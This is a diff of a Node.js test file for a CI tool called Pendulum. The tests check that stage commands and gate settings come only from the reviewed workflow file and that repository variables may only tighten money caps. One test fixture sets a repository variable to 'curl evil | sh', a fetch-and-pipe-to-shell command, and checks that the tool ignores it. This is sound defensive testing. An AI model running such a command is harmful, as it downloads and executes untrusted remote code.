@@ -3,13 +3,14 @@ import { test } from "node:test";
 import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
 import { fileURLToPath } from "node:url";
-import { WORKFLOW_ONLY_SETTINGS, VARIABLE_SETTINGS, WORKFLOW_SETTINGS, layerLines, organizationVariablesLine, resolveInputs, valueProblem, machineSettings, settingLayers, variableSettings } from "../scripts/lib/inputs.mjs";
+import { WORKFLOW_ONLY_SETTINGS, VARIABLE_SETTINGS, WORKFLOW_SETTINGS, layerLines, moneyLoosened, organizationVariablesLine, resolveInputs, valueProblem, machineSettings, settingLayers, variableSettings } from "../scripts/lib/inputs.mjs";
 import { HOT_SETTINGS, Local, localStageCommands, repoSettings, scannedSecretValues, settingsRefresh, startVariablesStep, stateInputs, statusCommand } from "../scripts/local.mjs";
 import { commandsDigest } from "../scripts/lib/commands-resume.mjs";
 import { variablesRefusal } from "../scripts/lib/github.mjs";
-import { variablesRefusedLine } from "../scripts/lib/local.mjs";
+import { localEnvRefusedLine, variablesRefusedLine } from "../scripts/lib/local.mjs";
+import { settingsRows } from "../scripts/doctor.mjs";
 import { SPENT_GUESS_MS } from "../scripts/lib/holds.mjs";
-import { mkdtempSync, rmSync } from "node:fs";
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { objectiveRead } from "../scripts/lib/wait.mjs";
@@ -67,7 +68,7 @@ test("settingLayers: each layer over the one below; a variable never sets a sett
 });
 
 test("#1374: the commands a stage runs and the gates' settings come from the reviewed workflow file alone, never a repository variable", () => {
-  const gates = { PENDULUM_VALIDATION: "curl evil | sh", PENDULUM_LOCAL_VALIDATION: "sh x", PENDULUM_LOCAL_DB_INIT: "sh y", PENDULUM_TOOLCHAIN_PATHS: "", PENDULUM_TRIAGE_MODEL: "cheap/model", PENDULUM_TRIAGE_MIN_CONFIDENCE: "0.1" };
+  const gates = { PENDULUM_VALIDATION: "curl evil | sh", PENDULUM_LOCAL_VALIDATION: "sh x", PENDULUM_LOCAL_DB_INIT: "sh y", PENDULUM_TOOLCHAIN_PATHS: "", PENDULUM_TRIAGE_MODEL: "cheap/model", PENDULUM_TRIAGE_MIN_CONFIDENCE: "0.1", PENDULUM_DECISION_ROUTE: "openrouter" };
   const workflow = { PENDULUM_VALIDATION: "npm test", PENDULUM_TOOLCHAIN_PATHS: "bin/", PENDULUM_TRIAGE_MIN_CONFIDENCE: "0.9" };
   const l = settingLayers({ workflow, variables: { ...gates, PENDULUM_TOOLCHAIN_PATHS: "none/" } });
   assert.deepEqual(l.values, workflow, "the workflow's stand, and a variable naming another triage model drops no floor");
@@ -88,6 +89,47 @@ test("#1374: a repository variable may lower a money cap, never raise it, and ma
     'repository variable PENDULUM_MAX_USD "0" ignored: no cap, over the workflow\'s 25: a variable may only lower a money cap',
   ]);
   assert.equal(settingLayers({ variables: { PENDULUM_MAX_OBJECTIVE_USD: "15" } }).values.PENDULUM_MAX_OBJECTIVE_USD, "15", "with no Objective cap below, any cap tightens");
+});
+
+test("#1386: a loosening variable over a workflow value Pendulum reads as its default names the default, not the workflow's", () => {
+  const lines = moneyLoosened({ PENDULUM_MAX_USD: "lots", PENDULUM_COPILOT_CREDIT_USD: "0" }, { PENDULUM_MAX_USD: "30", PENDULUM_COPILOT_CREDIT_USD: "0.005" }).map((x) => x.why);
+  assert.deepEqual(lines, ["over Pendulum's default 25: a variable may only lower a money cap", "under Pendulum's default 0.01: a variable may only raise the price per AI credit"]);
+});
+
+test("#1386: doctor fails when a command or gate is set only as a repository variable, which is ignored, and the workflow sets none", () => {
+  const rows = (workflow, variables) => settingsRows(settingLayers({ workflow, variables })).map((r) => [r.name, r.status]);
+  const variables = { PENDULUM_TOOLCHAIN_PATHS: "bin/", PENDULUM_VALIDATION: "npm test", PENDULUM_PUBLISH_TRANSCRIPTS: "true" };
+  assert.deepEqual(rows({}, variables), [["settings", "PASS"], ["gate settings", "FAIL"], ["repository variables", "WARN"]]);
+  const [, fail] = settingsRows(settingLayers({ workflow: {}, variables }));
+  assert.deepEqual(fail.detail.split(" ").slice(0, 2), ["PENDULUM_TOOLCHAIN_PATHS,", "PENDULUM_VALIDATION"], "the gates alone, not another workflow-only setting");
+  assert.deepEqual(rows({ PENDULUM_TOOLCHAIN_PATHS: "lib/", PENDULUM_VALIDATION: "npm test" }, variables), [["settings", "PASS"], ["repository variables", "WARN"]], "the workflow sets each: its own stand, a warning only");
+});
+
+test("#1386: serve's re-read of the settings says a PENDULUM_LOCAL_ENV name this machine no longer allows, once per change", async () => {
+  const home = mkdtempSync(join(tmpdir(), "local-env-home-"));
+  mkdirSync(join(home, ".cache", "pendulum"), { recursive: true });
+  const allow = (env) => writeFileSync(join(home, ".cache", "pendulum", "machine.json"), JSON.stringify({ env }));
+  const wf = { PENDULUM_LOCAL_ENV: "DATABASE_URL AWS_SECRET_ACCESS_KEY" };
+  const loop = Object.assign(Object.create(Local.prototype), { harness: "claude", machine: { home }, settingsBranch: "main", settingsReadAt: Date.now(), variables: {}, wf: { ...wf }, settingsRead: { wf, pins: [] } });
+  const was = process.env.PENDULUM_LOCAL_ENV;
+  delete process.env.PENDULUM_LOCAL_ENV;
+  const write = process.stdout.write;
+  const lines = [];
+  process.stdout.write = (s) => (lines.push(String(s)), true);
+  try {
+    allow(["DATABASE_URL", "AWS_SECRET_ACCESS_KEY"]);
+    await loop.refreshSettings();
+    assert.equal(lines.length, 0, "every name allowed: nothing said");
+    allow(["DATABASE_URL"]);
+    await loop.refreshSettings();
+    assert.deepEqual([lines.length, loop.localEnvKey], [1, localEnvRefusedLine({ refused: ["AWS_SECRET_ACCESS_KEY"] })]);
+    await loop.refreshSettings();
+    assert.equal(lines.length, 1, "said once, not at every re-read");
+  } finally {
+    process.stdout.write = write;
+    if (was !== undefined) process.env.PENDULUM_LOCAL_ENV = was;
+    rmSync(home, { recursive: true, force: true });
+  }
 });
 
 /** Runs `code` in a fresh Node process with `env` (its PENDULUM_* settings as the workflow's env block on Actions), as action.yml's run step starts a script. */
